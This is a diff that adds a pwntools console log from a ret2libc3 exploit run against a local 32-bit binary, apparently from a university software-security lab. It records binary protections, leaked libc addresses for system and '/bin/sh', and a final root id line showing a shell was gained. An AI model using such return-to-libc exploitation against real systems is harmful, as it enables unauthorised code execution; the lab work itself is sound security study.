@@ -1,0 +1,23 @@
+[*] '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+    Debuginfo:  Yes
+[x] Starting local process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3'
+[+] Starting local process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3': pid 647
+[+] __libc_start_main = 0xf7da0560
+[+] libc base         = 0xf7d7f000
+[+] system            = 0xf7dc6cd0
+[+] /bin/sh           = 0xf7f380d5
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 9B
+[x] Receiving all data: 48B
+[+] Receiving all data: Done (48B)
+[*] Process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 647)
+PWNED_2A
+uid=0(root) gid=0(root) groups=0(root)
+
